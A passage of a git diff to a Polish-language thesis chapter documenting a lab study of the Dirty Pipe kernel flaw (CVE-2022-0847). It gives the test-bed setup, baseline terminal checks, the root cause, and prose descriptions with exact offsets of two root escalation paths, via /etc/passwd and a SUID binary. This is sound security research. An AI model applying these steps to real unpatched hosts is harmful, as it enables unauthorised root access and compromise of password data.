@@ -2,204 +2,271 @@
 
 \section{Konfiguracja i architektura środowiska}\label{sec:cs4-srodowisko}
 
-Czwarte studium przypadku bada scenariusz lokalnej eskalacji uprawnień bezpośrednio na granicy przestrzeni użytkownika (\textit{Ring 3}) oraz przestrzeni jądra (\textit{Ring 0}) w kontekście ochrony systemowej bazy haseł \code{/etc/shadow}. Stanowisko odniesienia uruchomiono w środowisku wirtualnym \code{VMware Workstation Pro} na maszynie o nazwie hosta \code{cs4lab} z zainstalowanym systemem operacyjnym Ubuntu 22.04.5 LTS (\code{x86_64}) oraz podatnym jądrem z linii głównej \code{5.15.20-051520-generic}, przy jednoczesnym zachowaniu standardowego, załatanego jądra dystrybucyjnego w menu rozruchowym GRUB na potrzeby analizy porównawczej mechanizmu poprawki.
+Czwarte studium przypadku bada lokalną eskalację uprawnień na granicy przestrzeni użytkownika (\textit{Ring 3}) oraz przestrzeni jądra (\textit{Ring 0}) w kontekście ochrony systemowej bazy haseł \code{/etc/shadow}. Środowisko testowe zbudowano w Oracle VirtualBox jako parę maszyn wirtualnych połączonych izolowaną siecią \code{Host-Only} (\mbox{\code{192.168.56.0/24}}): maszynę atakującą Kali Linux (\code{192.168.56.101}) z frameworkiem Metasploit oraz serwer docelowy \code{cs4lab} (\code{192.168.56.102}) z systemem Ubuntu 22.04.5 LTS Server (\code{x86_64}) uruchomionym w klasycznym trybie BIOS bez mechanizmów Secure Boot i TPM.
 
-W systemie zdefiniowano konto administracyjne \code{cs4admin} (z uprawnieniami \code{sudo}, użyte wyłącznie do konfiguracji stanowiska i zabezpieczenia kopii zapasowych) oraz całkowicie nieuprzywilejowane konto testowe \code{cs4user} (\code{uid=1001}, \code{gid=1001}, brak przynależności do grup \code{sudo}, \code{adm} czy \code{lxd}). Szczegółowe parametry środowiska wraz z aktywnymi mechanizmami ochronnymi jądra zestawiono w Tabeli~\ref{tab:cs4-srodowisko}.
+Na maszynie \code{cs4lab} utrzymano w menu rozruchowym GRUB parę jąder z tej samej gałęzi \code{5.15}: podatne jądro z linii głównej (\textit{mainline}) \code{5.15.20-051520-generic} (użyte w etapach identyfikacji, eksploatacji oraz testu filtra \code{seccomp-bpf}) oraz dystrybucyjne, załatane jądro \code{5.15.0-203-generic} z repozytorium \code{jammy-security} (użyte w etapie weryfikacji poprawki jądra). Utworzono konto administracyjne \code{cs4admin} (\code{uid=1000}, grupa \code{sudo}, użyte wyłącznie do konfiguracji stanowiska, odczytu telemetrii bazowej i przełączania jądra w GRUB) oraz nieuprzywilejowane konto testowe \code{cs4user} (\code{uid=1001}, \code{gid=1001}, przynależność wyłącznie do grupy \code{1001(cs4user)}, bez uprawnień \code{sudo}, \code{shadow}, \code{adm}, \code{docker} ani \code{lxd}). Dla wszystkich kont lokalnych (\code{root}, \code{cs4admin}, \code{cs4user}) zastosowano domyślny w Ubuntu 22.04 algorytm skrótu \code{yescrypt} (\code{$y$j9T$}). Parametry środowiska zestawiono w Tabeli \ref{tab:cs4-srodowisko}, a topologię sieciową przedstawiono na Rysunku \ref{fig:cs4-architecture}.
 
+\vspace{-0.5em}
 \begin{table}[H]
   \centering
   \caption{Parametry środowiska testowego oraz aktywnych zabezpieczeń jądra w Studium przypadku 4}\label{tab:cs4-srodowisko}
   \tablefont
-  \renewcommand{\arraystretch}{0.90}
+  \renewcommand{\arraystretch}{0.88}
   \begin{tabularx}{\linewidth}{L{4.0cm} Y}
     \toprule
     \hcell{Komponent} & \hcell{Konfiguracja i obserwowane parametry} \\
     \midrule
-    System operacyjny i jądro & Ubuntu 22.04.5 LTS (\code{x86\_64}, host \code{cs4lab}), jądro \code{5.15.20-051520-generic} (\code{SMP Feb 5 2022}) \\
-    Konto nieuprzywilejowane & \code{cs4user} (\code{uid=1001}, \code{gid=1001}, \code{groups=1001}) -- brak uprawnień \code{sudo}/\code{lxd} \\
-    Ochrona bazy haseł & \code{/etc/shadow}: \code{0640 root:shadow}; \code{/etc/passwd}: \code{0644 root:root}; cel \code{SUID}: \code{/usr/bin/chsh} (\code{-rwsr-xr-x}, 44\,808 B) \\
-    Sprzętowe ochrony CPU & Aktywne flagi \code{SMEP} oraz \code{SMAP} (\code{/proc/cpuinfo}) \\
-    Ochrony pamięci i \code{sysctl} & Aktywny \code{KASLR} (brak \code{nokaslr} w \code{/proc/cmdline}); \code{kptr\_restrict=1}, \code{dmesg\_restrict=1}, \code{yama.ptrace\_scope=1} \\
-    Obowiązkowa kontrola (MAC) & Moduł \code{AppArmor} załadowany: 39 profili w trybie wymuszania (\textit{enforce mode}) \\
+    Maszyna docelowa (\code{cs4lab}) & Ubuntu 22.04.5 LTS Server (\code{x86_64}), VirtualBox (BIOS, brak Secure Boot/TPM), \code{192.168.56.102} \\
+    Para jąder w GRUB & Podatne mainline \code{5.15.20-051520-generic}; załatane dystrybucyjne \mbox{\code{5.15.0-203-generic}} (\code{jammy-security}) \\
+    Maszyna atakująca & Kali Linux (\code{192.168.56.101}), Metasploit Framework \\
+    Sieć laboratoryjna & VirtualBox \code{Host-Only}, \mbox{\code{192.168.56.0/24}} (sieć izolowana) \\
+    Konto nieuprzywilejowane & \code{cs4user} (\code{uid=1001}, \code{gid=1001}, \code{groups=1001}) - brak praw \code{sudo}, \code{shadow}, \code{lxd} \\
+    Zasoby uwierzytelniania & \code{/etc/shadow}: \code{0640 root:shadow} (\code{yescrypt}); \code{/etc/passwd}: \code{0644 root:root}; cel \code{SUID}: \code{/bin/passwd} (\code{4755}, 59\,976 B) \\
+    Mechanizmy ochrony jądra i MAC & Aktywny \code{KASLR}, bit \code{NX}, mitygacje \code{Spectre V1/V2}; \code{kptr_restrict=1}, \code{dmesg_restrict=1}, \code{yama.ptrace_scope=1}; AppArmor (37 profili \textit{enforce}) \\
     \bottomrule
   \end{tabularx}
 \end{table}
+\vspace{-0.5em}
 
-W ramach weryfikacji stanu bazowego stanowiska potwierdzono, że domyślne bariery DAC oraz konfiguracja zabezpieczeń jądra działają prawidłowo: nieuprzywilejowany użytkownik \code{cs4user} nie ma możliwości odczytu pliku \code{/etc/shadow} (\code{Permission denied}), w jądrze włączone są mechanizmy \code{KASLR}, \code{SMEP}, \code{SMAP}, ograniczenia odczytu wskaźników jądra oraz profile \code{AppArmor} (Listing \ref{lst:cs4-baseline}).
+\TikzFigure[0.65]{cs4/cs4_architecture.tex}{Architektura środowiska testowego w izolowanej sieci \texttt{Host-Only}.}{fig:cs4-architecture}
+
+Weryfikacja stanu bazowego na jądrze \code{5.15.20-051520-generic} potwierdziła prawidłowe działanie barier DAC oraz standardowych mechanizmów utwardzania jądra: aktywny \code{KASLR} (brak \code{nokaslr} w \code{/proc/cmdline}), ochronę \code{NX}, ograniczenia odczytu wskaźników jądra i śledzenia procesów, 37 profili AppArmor w trybie wymuszania oraz brak dostępu konta \code{cs4user} do pliku \code{/etc/shadow} (Listing \ref{lst:cs4-baseline}).
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.4em, belowskip=0.4em, caption={Weryfikacja stanu bazowego systemu oraz aktywnych zabezpieczeń na koncie \texttt{cs4user}}, label={lst:cs4-baseline}]
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.4em, belowskip=0.4em, caption={Weryfikacja stanu bazowego systemu oraz uprawnień konta \texttt{cs4user} na jądrze \texttt{5.15.20}}, label={lst:cs4-baseline}]
 cs4admin@cs4lab:~$ uname -a
 Linux cs4lab 5.15.20-051520-generic #202202050734 SMP Sat Feb 5 12:38:26 UTC 2022 x86_64 x86_64 x86_64 GNU/Linux
 cs4admin@cs4lab:~$ grep "" /proc/sys/kernel/kptr_restrict /proc/sys/kernel/dmesg_restrict /proc/sys/kernel/yama/ptrace_scope
 /proc/sys/kernel/kptr_restrict:1
 /proc/sys/kernel/dmesg_restrict:1
 /proc/sys/kernel/yama/ptrace_scope:1
-cs4admin@cs4lab:~$ grep -oE "\bsmep\b|\bsmap\b" /proc/cpuinfo | sort -u
-smap
-smep
+cs4admin@cs4lab:~$ grep -oE "\b(nx|smep|smap|pti)\b" /proc/cpuinfo | sort -u
+nx
 cs4admin@cs4lab:~$ cat /proc/cmdline
-BOOT_IMAGE=/vmlinuz-5.15.20-051520-generic root=/dev/mapper/ubuntu--vg-ubuntu--lv ro
-cs4admin@cs4lab:~$ sudo aa-status | head -n 4
+BOOT_IMAGE=/boot/vmlinuz-5.15.20-051520-generic root=UUID=9a088abc-56ef-45e4-888e-cde6f903588b ro console=tty1 console=ttyS0
+cs4admin@cs4lab:~$ sudo aa-status | head -n 3
 apparmor module is loaded.
-39 profiles are loaded.
-39 profiles are in enforce mode.
+37 profiles are loaded.
+37 profiles are in enforce mode.
 cs4user@cs4lab:~$ id
 uid=1001(cs4user) gid=1001(cs4user) groups=1001(cs4user)
+cs4user@cs4lab:~$ ls -l /etc/passwd /etc/shadow /bin/passwd
+-rwsr-xr-x 1 root root   59976 Feb  6  2024 /bin/passwd
+-rw-r--r-- 1 root root    1812 Dec  8 21:22 /etc/passwd
+-rw-r----- 1 root shadow  1164 Dec  8 21:41 /etc/shadow
 cs4user@cs4lab:~$ cat /etc/shadow
 cat: /etc/shadow: Permission denied
-cs4user@cs4lab:~$ ls -la /usr/bin/chsh
--rwsr-xr-x 1 root root 44808 Feb  6  2024 /usr/bin/chsh
 \end{lstlisting}
 \end{minipage}
 
 \section{Charakterystyka wektora i analiza podatności}\label{sec:cs4-teoria-podatnosc}
 
-Badanym wektorem jest podatność \textbf{Dirty Pipe} oznaczona identyfikatorem \code{CVE-2022-0847} \cite{kellermann-dirtypipe,mitre-cve-2022-0847}, klasyfikowana w bazie słabości jako \code{CWE-665} (\textit{Improper Initialization}) \cite{mitre-cwe-665} oraz w modelu \textit{MITRE ATT\&CK} jako technika \code{T1068} (\textit{Exploitation for Privilege Escalation}) \cite{mitre-attack-t1068}. Błąd ten występował w jądrach Linux od wersji \code{5.8} do \code{5.16.10} (oraz gałęziach LTS przed \code{5.15.25} i \code{5.10.102}), co obejmuje badane jądro \code{5.15.20}.
+Podatność Dirty Pipe (\code{CVE-2022-0847}) \cite{kellermann-dirtypipe,mitre-cve-2022-0847} klasyfikowana jest jako \code{CWE-665} (\textit{Improper Initialization}) \cite{mitre-cwe-665}, a w \textit{MITRE ATT\&CK} odpowiada technice \code{T1068} (\textit{Exploitation for Privilege Escalation}) \cite{mitre-attack-t1068}. W głównym drzewie rozwojowym jądra Linux (\textit{mainline}) błąd obejmował wydania od wersji \code{5.8} do wydań starszych niż \code{5.16.11}, \code{5.15.25} oraz \code{5.10.102}. W dystrybucjach takich jak Ubuntu poprawki bezpieczeństwa są przenoszone wstecznie (\textit{backport}) do pakietu jądra przy zachowaniu bazowego numeru gałęzi i podniesieniu numeru ABI (biuletyn \code{USN-5317-1} \cite{canonical-usn-5317-1} dla wcześniejszych wydań). Wydane w kwietniu 2022 roku Ubuntu 22.04 LTS posiadało łatkę w oficjalnych pakietach dystrybucyjnych \code{5.15.0-xx-generic} od premiery, dlatego do odtworzenia podatnego zachowania użyto obrazu mainline \code{5.15.20-051520-generic}.
 
-\lead{Mechanizm pamięci podręcznej stron (Page Cache) i buforów potoków (pipe)}
-W celu przyspieszenia operacji wejścia/wyjścia jądro Linux buforuje odczytywane bloki plików w pamięci operacyjnej w ramach mechanizmu \textbf{Page Cache}, dzieląc dane na strony o rozmiarze 4\,KiB (\code{PAGE_SIZE = 4096} bajtów). Równolegle komunikacja międzyprocesowa przez potoki nienazwane (\code{pipe(2)}) opiera się na pierścieniowym buforze struktur \code{struct pipe_buffer}, z których każda opisuje pojedynczą stronę pamięci. Aby ograniczyć fragmentację przy wielu małych operacjach zapisu (\code{write(2)}), jądro wykorzystuje flagę \code{PIPE_BUF_FLAG_CAN_MERGE}: jeżeli ostatnio używany bufor potoku ma wolne miejsce i posiada zapaloną tę flagę, kolejne dane są dopisywane do tej samej strony zamiast alokować nową.
+\lead{Pamięć podręczna stron (Page Cache) i pierścień buforów potoku}
+Podsystem wejścia/wyjścia jądra Linux buforuje bloki odczytywanych plików w pamięci operacyjnej w ramach mechanizmu \textit{Page Cache}, organizując dane w strony o rozmiarze 4\,KiB (\code{PAGE_SIZE = 4096} bajtów). Komunikacja międzyprocesowa przez potoki nienazwane (\code{pipe(2)}) korzysta z tablicy pierścieniowej \code{pipe->bufs} (domyślnie 16 slotów typu \code{struct pipe_buffer}), z których każdy opisuje pojedynczą stronę pamięci. Aby ograniczyć narzut alokacji przy sekwencji niewielkich zapisów (\code{write(2)}), jądro oznacza strony anonimowe potoku flagą \code{PIPE_BUF_FLAG_CAN_MERGE}: gdy bieżący slot ma wolne miejsce i aktywną tę flagę, kolejne bajty dopisywane są do tej samej strony zamiast przydzielania nowego bufora.
 
-\lead{Błąd inicjalizacji w \texttt{lib/iov\_iter.c} i ominięcie kontroli DAC/MAC}
-Przyczyną źródłową \code{CVE-2022-0847} był brak inicjalizacji pola \code{flags} w strukturze \code{struct pipe_buffer} wewnątrz funkcji \code{copy_page_to_iter_pipe()} oraz \code{push_pipe()} w pliku źródłowym \code{lib/iov_iter.c} jądra Linux \cite{kellermann-dirtypipe}:
+\lead{Błąd inicjalizacji w \texttt{lib/iov\_iter.c} i obejście kontroli DAC/MAC}
+Przyczyną źródłową \code{CVE-2022-0847} był brak zerowania pola \code{buf->flags} w funkcjach \code{copy_page_to_iter_pipe()} oraz \code{push_pipe()} w pliku \code{lib/iov_iter.c} \cite{kellermann-dirtypipe}:
 \begin{enumerate}
-    \item \textbf{Pozostawienie flagi \code{PIPE_BUF_FLAG_CAN_MERGE}:} nieuprzywilejowany proces może najpierw wypełnić cały pierścień potoku danymi (co zapala flagę \code{PIPE_BUF_FLAG_CAN_MERGE} we wszystkich jego wpisach \code{pipe_buffer}), a następnie opróżnić potok poprzez \code{read(2)}. Same struktury \code{pipe_buffer} są zwalniane częściowo -- ich pole \code{flags} zachowuje ustawiony bit możliwości scalania.
-    \item \textbf{Połączenie strony Page Cache z potokiem przez \code{splice(2)}:} proces otwiera chroniony plik docelowy wyłącznie w trybie do odczytu (\code{O_RDONLY}) -- co jest w pełni dozwolone dla plików takich jak \code{/etc/passwd} (\code{0644}) czy programów z bitem \code{SUID root} (np. \code{/usr/bin/chsh}, \code{4755}) -- i wywołuje \code{splice(2)} z przesunięciem przynajmniej 1 bajtu do potoku. W celu optymalizacji (tryb \textit{zero-copy}) funkcja \code{copy_page_to_iter_pipe()} umieszcza w \code{pipe_buffer} wskaźnik bezpośrednio na stronę jądra w \textit{Page Cache}, lecz nie zeruje pola \code{buf->flags}.
-    \item \textbf{Nieuprawniony zapis do bufora strony:} kolejne wywołanie \code{write(2)} do tego samego potoku sprawdza wyłącznie obecność flagi \code{PIPE_BUF_FLAG_CAN_MERGE} i dopisuje dane użytkownika bezpośrednio do podpiętej strony \textit{Page Cache} w granicach bieżącej strony 4\,KiB (bez przekraczania granicy strony i bez powiększania rozmiaru pliku). Weryfikacja praw dostępu DAC i MAC odbywa się wyłącznie w momencie wywołania \code{open()}, dlatego operacja zapisu do pamięci podręcznej całkowicie omija kontrolę uprawnień systemu plików.
+    \item \textbf{Pozostawienie bitu \code{PIPE_BUF_FLAG_CAN_MERGE} w pierścieniu \code{pipe->bufs}:} nieuprzywilejowany proces wypełnia cały bufor potoku przez \code{write(2)} (ustawiając \code{PIPE_BUF_FLAG_CAN_MERGE} we wszystkich 16 slotach), a następnie opróżnia go przez \code{read(2)}. Sama tablica pierścienia \code{pipe->bufs} pozostaje zaalokowana; funkcja \code{pipe_buf_release()} zwalnia referencję do strony pamięci, lecz nie zeruje pola \code{flags} w opuszczonych slotach.
+    \item \textbf{Podpięcie strony \textit{Page Cache} przez \code{splice(2)}:} proces otwiera plik docelowy wyłącznie do odczytu (\code{O_RDONLY}) - co jest dozwolone dla plików z prawem \code{o+r}, takich jak \code{/etc/passwd} (\code{0644}) lub binariów \code{SUID root} (\code{/bin/passwd}, \code{4755}) - i wywołuje \code{splice(2)}, przenosząc co najmniej 1 bajt do potoku. W trybie bezkopiowym (\textit{zero-copy}) funkcja \code{copy_page_to_iter_pipe()} zapisuje w slocie wskaźnik bezpośrednio na zbuforowaną stronę w \textit{Page Cache}, nie inicjalizując pola \code{buf->flags}.
+    \item \textbf{Zapis do zbuforowanej strony bez kontroli praw:} kolejne wywołanie \code{write(2)} do tego samego potoku sprawdza obecność flagi \code{PIPE_BUF_FLAG_CAN_MERGE} i kopiuje dane z przestrzeni użytkownika wprost do strony \textit{Page Cache}. Ponieważ kontrola DAC (\code{inode_permission()}) i MAC odbywa się wyłącznie w momencie \code{openat(2)}, operacja zapisu w pamięci podręcznej omija uprawnienia systemu plików.
 \end{enumerate}
 
-W przeciwieństwie do podatności typu \textit{memory corruption} (np. przepełnienia sterty jądra czy \textit{use-after-free}), wektor Dirty Pipe nie wymaga poznania adresów przestrzeni jądra ani wykonywania własnego kodu w \textit{Ring 0}. W rezultacie aktywne w środowisku mechanizmy sprzętowe i pamięciowe -- \code{KASLR}, \code{SMEP}, \code{SMAP}, \code{kptr_restrict} oraz domyślne profile \code{AppArmor} -- pozostają całkowicie bezskuteczne wobec tego błędu logiki. Przepływ danych oraz porównanie ścieżki standardowej z obejściem przez \textit{Page Cache} przedstawiono na Rysunku~\ref{fig:cs4-dirtypipe}.
+W przeciwieństwie do błędów uszkodzenia pamięci (\textit{memory corruption}), Dirty Pipe nie wymaga ujawnienia adresów jądra ani wykonywania kodu w \textit{Ring 0}. Aktywne w środowisku mechanizmy ochrony pamięci (\code{KASLR}, \code{NX}, \code{kptr_restrict}, mitygacje \code{Spectre}) oraz domyślne profile AppArmor nie zatrzymują tego błędu logiki. Przepływ standardowej kontroli zapisu oraz obejścia przez \textit{Page Cache} zestawiono na Rysunku \ref{fig:cs4-dirtypipe}.
 
 \TikzFigure[0.95]{cs4/dirtypipe_pagecache.tex}{Porównanie standardowej kontroli dostępu DAC/MAC przy zapisie z mechanizmem obejścia w podatności Dirty Pipe (\texttt{CVE-2022-0847}).}{fig:cs4-dirtypipe}
 
-\section{Przebieg eksploatacji i eskalacja uprawnień}\label{sec:cs4-eksploatacja}
-
-W ramach eksperymentalnej oceny wektora \code{CVE-2022-0847} na stanowisku \code{cs4lab} zweryfikowano z poziomu nieuprzywilejowanego konta \code{cs4user} (\code{UID 1001}) spełnienie warunków brzegowych podsystemu \textit{Page Cache} dla kluczowych zasobów uwierzytelniania (\code{/etc/shadow}, \code{/etc/passwd} oraz pliku \code{SUID} \code{/usr/bin/chsh}), a następnie przeanalizowano na bazie uzyskanych pomiarów obie pośrednie ścieżki eskalacji prowadzące do kompromitacji bazy haseł.
-
-\lead{Warunki brzegowe wektora i odporność \texttt{/etc/shadow} na bezpośredni zapis}
-Konstrukcja mechanizmu potoków oraz wywołania \code{splice(2)} w jądrze Linux sprawia, że błąd Dirty Pipe nie pozwala na dowolną modyfikację każdego pliku w systemie, lecz podlega czterem ścisłym ograniczeniom architektonicznym \cite{kellermann-dirtypipe,linux-man-pages}:
+\lead{Warunki brzegowe wektora i pośrednia droga do \texttt{/etc/shadow}}
+Konstrukcja potoków oraz \code{splice(2)} nakłada cztery ograniczenia architektoniczne \cite{kellermann-dirtypipe,linux-man-pages}:
 \begin{enumerate}
-    \item \textbf{Wymóg posiadania prawa odczytu (\code{O_RDONLY}):} aby podpiąć stronę pliku z \textit{Page Cache} do struktury \code{struct pipe_buffer}, proces w przestrzeni użytkownika musi najpierw uzyskać prawidłowy deskryptor pliku otwartego do odczytu. Na tym etapie warstwa VFS standardowo egzekwuje kontrolę DAC (\code{inode_permission()}) oraz polityki MAC. Ponieważ plik \code{/etc/shadow} (\code{inode = 394804}, 1227 B) posiada uprawnienia \code{0640 root:shadow}, śledzenie wywołań systemowych narzędziem \code{strace} na koncie \code{cs4user} (\code{UID 1001}) potwierdza natychmiastowe odrzucenie wywołania \code{openat(AT_FDCWD, "/etc/shadow", O_RDONLY)} kodem błędu \code{-1 EACCES} (Listing \ref{lst:cs4-target-inspection}). W konsekwencji systemowa baza skrótów haseł jest całkowicie odporna na bezpośrednie nadpisanie z użyciem samego błędu \code{CVE-2022-0847}.
-    \item \textbf{Brak możliwości nadpisania pierwszego bajtu strony (\code{offset >= 1}):} umieszczenie referencji do zbuforowanej strony pliku w slocie pierścienia potoku wymaga uprzedniego przesłania do niego przez \code{splice(2)} co najmniej jednego bajtu z tej strony. Kolejna operacja \code{write(2)} dopisuje dane bezpośrednio za przesłanym fragmentem, co oznacza, że bajt o indeksie \code{0} każdej strony o rozmiarze 4\,KiB (\code{offset mod 4096 == 0}), w tym pierwszy bajt całego pliku, nie może zostać zmodyfikowany.
-    \item \textbf{Ograniczenie do granicy pojedynczej strony (\code{PAGE_SIZE = 4096} B):} operacja scalania danych kontrolowana przez flagę \code{PIPE_BUF_FLAG_CAN_MERGE} działa wyłącznie w obrębie wolnej przestrzeni bieżącej strony pamięci. Przekroczenie granicy 4096 bajtów powoduje alokację nowego, anonimowego bufora potoku zamiast kontynuacji zapisu na kolejnej stronie pliku.
-    \item \textbf{Niezmienność rozmiaru pliku w metadanych i-node:} dopisanie bajtów do zbuforowanej strony w pamięci RAM nie aktualizuje pola rozmiaru pliku (\code{i_size}) w strukturze \code{struct inode}. Wektor ten umożliwia zatem wyłącznie podmianę istniejących bajtów wewnątrz aktualnych granic pliku, bez możliwości dopisywania nowych rekordów poza znacznikiem końca pliku (\code{EOF}).
+    \item \textbf{Wymóg prawa odczytu (\code{O_RDONLY}):} proces musi otworzyć cel do odczytu; plik \mbox{\code{/etc/shadow}} (\code{0640 root:shadow}) odrzuca \code{openat(2)} konta \code{cs4user} kodem \code{EACCES}, więc nie może zostać nadpisany bezpośrednio.
+    \item \textbf{Ochrona pierwszego bajtu strony (\code{offset >= 1}):} podpięcie strony wymaga przeniesienia przez \code{splice(2)} co najmniej jednego bajtu; zapis zaczyna się dopiero za nim, więc bajt o indeksie \code{0} każdej strony 4\,KiB (\code{offset mod 4096 == 0}) pozostaje nienaruszony.
+    \item \textbf{Granica pojedynczej strony (\code{4096} B):} scalanie danych działa wyłącznie wewnątrz bieżącej strony pamięci; przekroczenie granicy 4\,KiB alokuje nowy, anonimowy bufor potoku.
+    \item \textbf{Stały rozmiar pliku (\code{i_size}):} zapis przez potok nie modyfikuje metadanych i-node, więc nie pozwala powiększać pliku poza znacznik końca pliku (\code{EOF}).
 \end{enumerate}
 
-\lead{Pośrednie ścieżki eskalacji do kontekstu \texttt{UID 0}}
-Ponieważ bezpośrednie otwarcie \code{/etc/shadow} jest blokowane przez prawa dostępu DAC, przełamanie ochrony bazy haseł w modelu zagrożenia Dirty Pipe odbywa się dwuetapowo -- poprzez modyfikację w \textit{Page Cache} innych krytycznych plików systemowych, które z założenia architektonicznego muszą posiadać globalne prawo odczytu (\code{o+r}). W literaturze przedmiotu wyróżnia się dwa główne warianty takiej eskalacji \cite{kellermann-dirtypipe}:
+Z tego powodu przełamanie ochrony \code{/etc/shadow} odbywa się pośrednio - przez modyfikację zasobu dostępnego globalnie do odczytu (\code{o+r}). Wyróżnia się dwa główne warianty eskalacji: usunięcie znacznika \code{x} w pierwszym wierszu \code{/etc/passwd} (przy przesunięciu \code{offset = 5} i wyrównaniu długości w polu GECOS, co wyłącza odpytywanie \code{/etc/shadow} przez \code{pam_unix}) albo tymczasowe nadpisanie kodu wykonywalnego programu \code{SUID root} (\code{/bin/passwd}) od przesunięcia \code{offset = 1} (z zachowaniem pierwszego bajtu nagłówka ELF \code{0x7f}), wykonanie go przez \code{execve(2)} z \code{EUID = 0} i odtworzenie oryginalnych bajtów pliku. Zestawienie zasobów uwierzytelniania na \code{cs4lab} przedstawiono w Tabeli \ref{tab:cs4-cele-zasoby}, a sekwencję stanów slotu \code{struct pipe_buffer} podczas manipulacji \textit{Page Cache} w Tabeli \ref{tab:cs4-stany-bufora}.
 
-\begin{itemize}
-    \item \textbf{Wariant A -- Modyfikacja jawnej bazy kont \code{/etc/passwd} (\code{0644 root:root}, \code{inode = 394808}, 1875 B):} plik \code{/etc/passwd} mieści się w całości w pojedynczej stronie \textit{Page Cache} (1875 B < 4096 B) i jest dostępny do odczytu dla każdego procesu w systemie, co pozwala na legalne wywołanie \code{open("/etc/passwd", O_RDONLY)}. Zrzut szesnastkowy pierwszego rekordu na stanowisku \code{cs4lab} (\code{xxd} w Listingu \ref{lst:cs4-target-inspection}) potwierdził, że w wierszu \code{root:x:0:0:root:/root:/bin/bash} znak \code{x} (bajt \code{0x78}) leży pod przesunięciem \code{offset = 5} (\code{0x05 >= 1}) i informuje moduł \code{pam_unix}, że właściwy kryptogram hasła znajduje się w \code{/etc/shadow} (por. Rozdział \ref{sec:ochrona-bazy-hasel}). Aby usunąć znacznik \code{x} mimo ograniczenia niezmienności rozmiaru pliku (\code{i_size = 1875} B), pozostałą część pierwszego wiersza przesuwa się o jeden bajt w lewo, kompensując ubytek pojedynczym znakiem w polu komentarza GECOS (np. \code{:root :}), dzięki czemu znak końca linii pozostaje pod tym samym przesunięciem \code{0x1f}. Proces uwierzytelniania (np. \code{su}), odczytując tak zmodyfikowaną stronę \code{/etc/passwd} z \textit{Page Cache}, pomija weryfikację skrótu z \code{/etc/shadow} i przyznaje sesję z pełnymi przywilejami \code{root}.
-    \item \textbf{Wariant B -- Tymczasowa podmiana kodu w pliku \code{SUID root} (np. \code{/usr/bin/chsh}, \code{4755 root:root}, \code{inode = 572}, 44\,808 B):} binaria wykonywalne z bitem \code{SUID} również posiadają prawa odczytu dla wszystkich użytkowników (\code{-rwsr-xr-x}). Inspekcja nagłówka ELF pliku \code{/usr/bin/chsh} narzędziem \code{readelf} na badanym systemie (Listing \ref{lst:cs4-target-inspection}) wykazała, że wykonywalny segment kodu \code{PT_LOAD} rozpoczyna się od przesunięcia \code{0x3000}, natomiast punkt wejścia programu (\textit{Entry point}) wypada pod adresem \code{0x58e0}. Wewnątrz szóstej strony 4\,KiB (indeks 5, zakres \code{0x5000--0x5fff}) odpowiada to przesunięciu względnemu \code{0x58e0 mod 0x1000 = 0x8e0} (2272 B), co jednocześnie spełnia warunek \code{offset >= 1} (cztery początkowe bajty pliku \code{7f 45 4c 46} pozostają nienaruszone) oraz pozostawia \code{4096 - 2272 = 1824} B zapasu do granicy strony na krótki kod inicjujący. Nadpisanie tego obszaru w \textit{Page Cache} i wywołanie \code{execve(2)} sprawia, że jądro ładuje zmodyfikowaną stronę bezpośrednio z RAM z efektywnym identyfikatorem \code{EUID = 0} w strukturze \code{struct cred}, co umożliwia przywrócenie oryginalnych bajtów strony w pamięci oraz uruchomienie powłoki administracyjnej (\code{UID = 0}, \code{GID = 0}).
-\end{itemize}
+\begin{table}[H]
+  \centering
+  \caption{Podatność zasobów uwierzytelniania na manipulację w wektorze Dirty Pipe na hoście \texttt{cs4lab}}\label{tab:cs4-cele-zasoby}
+  \tablefont
+  \begin{tabularx}{\linewidth}{L{3.0cm} L{2.5cm} L{2.6cm} Y}
+    \toprule
+    \hcell{Zasób systemowy} & \hcell{Domyślne DAC} & \hcell{Bezpośredni \mbox{\code{splice(2)}}} & \hcell{Rola w scenariuszu eskalacji do bazy haseł} \\
+    \midrule
+    \mbox{\code{/etc/shadow}}\newline (1164 B) & \mbox{\code{0640}} \mbox{\code{root:shadow}} & \xmark\ Zablokowany (\mbox{\code{EACCES}}) & Odmowa \mbox{\code{openat(O_RDONLY)}} dla \code{cs4user}; dostęp możliwy wyłącznie pośrednio po uzyskaniu \mbox{\code{UID 0}} \\
+    \mbox{\code{/etc/passwd}}\newline (1812 B) & \mbox{\code{0644}} \mbox{\code{root:root}} & \cmark\ Możliwy (\mbox{\code{offset >= 1}}) & Usunięcie znacznika \code{x} na \mbox{\code{offset = 5}} w \textit{Page Cache} wyłącza weryfikację w \mbox{\code{/etc/shadow}} \\
+    \mbox{\code{/bin/passwd}}\newline (59\,976 B, ELF) & \mbox{\code{4755}} \mbox{\code{root:root}} & \cmark\ Możliwy (\mbox{\code{offset >= 1}}) & Tymczasowa podmiana kodu od bajtu 1 w \textit{Page Cache} przed wywołaniem \mbox{\code{execve(2)}} przyznaje procesowi \mbox{\code{EUID = 0}} \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
+
+\begin{table}[H]
+  \centering
+  \caption{Sekwencja zmian pól struktury \texttt{struct pipe\_buffer} podczas zapisu do strony \textit{Page Cache} (wariant \texttt{/etc/passwd})}\label{tab:cs4-stany-bufora}
+  \tablefont
+  \begin{tabularx}{\linewidth}{c L{2.6cm} L{2.6cm} L{2.8cm} Y}
+    \toprule
+    \hcell{Krok} & \hcell{Operacja systemowa} & \hcell{Wskaźnik \mbox{\code{buf->page}}} & \hcell{Pole \mbox{\code{buf->flags}}} & \hcell{Stan bufora i efekt w pamięci RAM} \\
+    \midrule
+    1 & Wypełnienie potoku (\mbox{\code{write(2)}}) & Strony anonimowe potoku & \mbox{\code{CAN_MERGE = 1}} & Alokacja wszystkich 16 slotów pierścienia \code{pipe->bufs} i ustawienie bitu scalania \\
+    2 & Opróżnienie potoku (\mbox{\code{read(2)}}) & Zwolniona referencja (\mbox{\code{len = 0}}) & \mbox{\code{CAN_MERGE = 1}} (pozostałość) & \code{pipe_buf_release()} oddaje stronę, lecz nie zeruje pola \code{flags} w slocie \\
